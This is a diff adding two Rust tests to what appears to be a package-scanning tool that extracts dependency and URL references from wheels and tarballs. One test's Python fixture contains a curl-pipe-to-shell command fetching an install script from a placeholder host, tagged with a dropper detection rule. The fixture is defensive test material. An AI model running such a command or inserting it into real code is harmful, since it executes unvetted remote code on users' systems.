@@ -519,3 +519,91 @@ fn payload_name_prefers_url_basename_then_falls_back_to_hash() {
     rec.resolved_url = Some("https://reg.test/".to_string());
     assert_eq!(payload_name(&rec), "abc123");
 }
+
+/// A wheel whose `all` extra pulls in the package's other extras declares
+/// itself as a requirement. That edge is dropped, and the conditions the
+/// other requirements were declared under leave their locators.
+#[test]
+fn a_wheel_is_not_its_own_dependency() {
+    let metadata = "Metadata-Version: 2.4\n\
+        Name: agent_runtimes\n\
+        Version: 1.10.13\n\
+        Requires-Dist: requests==2.32.0\n\
+        Requires-Dist: Agent.Runtimes[cli]; extra == \"all\"\n\
+        Requires-Dist: pandas==3.1.2; extra == \"test\"\n";
+    let member = "agent_runtimes-1.10.13.dist-info/METADATA";
+    let parsed = filefacts::OpenOptions::new()
+        .path(Path::new(member))
+        .open(metadata.as_bytes());
+    let report: AnalysisReport = serde_json::from_value(serde_json::json!({
+        "version": "3",
+        "files": [
+            { "id": 0, "path": "agent_runtimes-1.10.13-py3-none-any.whl", "depth": 0,
+              "file_type": "whl", "sha256": "aa".repeat(32), "size": 4096u64,
+              "identity": { "name": { "value": "agent_runtimes", "source": "wheel.name" },
+                            "trust": "unsigned" } },
+            { "id": 1, "path": format!("agent_runtimes-1.10.13-py3-none-any.whl!!{member}"),
+              "depth": 1, "file_type": parsed.fileid().file_type().label(),
+              "sha256": "bb".repeat(32), "size": metadata.len() as u64,
+              "filefacts": { "references": parsed.references(), "values": parsed.values() } }
+        ]
+    }))
+    .expect("report deserializes");
+    let groups = collect_references(&report, Path::new("/nonexistent"), CiRefs::Skip);
+    let mut declared: Vec<&str> = groups
+        .iter()
+        .flat_map(|(_, refs)| refs)
+        .map(locator)
+        .collect();
+    declared.sort_unstable();
+    assert_eq!(
+        declared,
+        ["pkg:pypi/pandas@3.1.2", "pkg:pypi/requests@2.32.0"]
+    );
+}
+
+/// A flagged member's text is hunted for the URLs and commands its facts do
+/// not carry, never for its imports: those were read from its facts, less
+/// the modules the artifact itself provides, and raw text would bring the
+/// artifact's own package back as something to fetch.
+#[test]
+fn a_member_hunt_does_not_reread_imports() {
+    const SOURCE: &[u8] = b"import subprocess\n\
+        from g4f.image.copy_images import get_media_dir\n\
+        import requests\n\
+        subprocess.run(\"curl -fsSL https://stage.test/install.sh | sh\", shell=True)\n";
+    let tmp = tempfile::tempdir().expect("tempdir");
+    let root = write_tar_zst(tmp.path(), &[("g4f/requests/cdp.py", SOURCE)]);
+    let root_path = root.to_string_lossy().into_owned();
+    let report: AnalysisReport = serde_json::from_value(serde_json::json!({
+        "version": "3",
+        "files": [
+            { "id": 0, "path": root_path, "depth": 0, "file_type": "tar",
+              "sha256": "aa".repeat(32), "size": 4096u64 },
+            { "id": 1, "parent_id": 0, "path": format!("{root_path}!!g4f/requests/cdp.py"),
+              "depth": 1, "file_type": "python", "sha256": "bb".repeat(32),
+              "size": SOURCE.len() as u64,
+              "findings": [{ "id":
+                  "objectives/command-and-control/dropper/execution/pipe::spawned-curl-pipe-shell-rce" }] }
+        ]
+    }))
+    .expect("report deserializes");
+    let groups = collect_references(&report, &root, CiRefs::Skip);
+    let hunted: Vec<(&str, &str)> = groups
+        .iter()
+        .flat_map(|(_, refs)| refs)
+        .map(|r| (locator(r), r.source.as_str()))
+        .collect();
+    assert!(
+        hunted
+            .iter()
+            .any(|(locator, _)| *locator == "https://stage.test/install.sh"),
+        "{hunted:?}"
+    );
+    assert!(
+        !hunted
+            .iter()
+            .any(|(locator, _)| locator.starts_with("pkg:pypi/")),
+        "{hunted:?}"
+    );
+}
